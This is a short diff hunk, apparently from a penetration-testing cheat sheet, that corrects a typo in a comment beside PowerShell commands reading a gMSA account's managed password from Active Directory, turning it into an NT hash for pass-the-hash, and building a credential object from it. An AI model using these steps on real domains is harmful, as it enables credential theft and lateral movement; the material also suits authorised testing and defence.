@@ -75,7 +75,7 @@ $mp = $gmsa.'msDS-ManagedPassword'
 ConvertFrom-ADManagedPasswordBlob $mp
 # Build a NT-Hash for PTH
 (ConvertFrom-ADManagedPasswordBlob $mp).SecureCurrentPassword | ConvertTo-NTHash
-# Alterantive: build a Credential-Object with the Plain Password
+# Alternative: build a Credential-Object with the Plain Password
 $cred = new-object system.management.automation.PSCredential "Domain\$TARGET_ACCOUNT",(ConvertFrom-ADManagedPasswordBlob $mp).SecureCurrentPassword
 ```
 
